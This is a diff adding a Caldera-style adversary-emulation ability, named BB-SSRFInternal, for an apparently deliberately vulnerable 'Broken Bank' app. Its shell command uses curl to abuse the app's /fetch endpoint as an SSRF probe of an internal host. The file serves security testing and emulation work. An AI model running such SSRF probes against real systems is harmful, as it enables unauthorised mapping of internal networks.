@@ -1,0 +1,54 @@
+﻿{
+    "ability_id":  "4a6cd5b0-31a7-46ac-8c34-4163b751dadb",
+    "tactic":  "discovery",
+    "technique_name":  "System Network Configuration Discovery",
+    "technique_id":  "T1016",
+    "name":  "BB-SSRFInternal",
+    "description":  "Use /fetch SSRF endpoint to probe internal network hosts [Ability created for Broken Bank]",
+    "executors":  [
+                      {
+                          "name":  "sh",
+                          "platform":  "linux",
+                          "command":  "curl -s \u0027http://localhost:8888/fetch?url=http://10.3.0.1/\u0027 2\u003e/dev/null",
+                          "code":  null,
+                          "language":  null,
+                          "build_target":  null,
+                          "payloads":  [
+
+                                       ],
+                          "uploads":  [
+
+                                      ],
+                          "timeout":  60,
+                          "parsers":  [
+
+                                      ],
+                          "cleanup":  [
+
+                                      ],
+                          "variations":  [
+
+                                         ],
+                          "additional_info":  {
+
+                                              }
+                      }
+                  ],
+    "requirements":  [
+
+                     ],
+    "privilege":  "",
+    "repeatable":  false,
+    "buckets":  [
+                    "discovery"
+                ],
+    "additional_info":  {
+
+                        },
+    "access":  {
+
+               },
+    "singleton":  false,
+    "plugin":  "",
+    "delete_payload":  true
+}
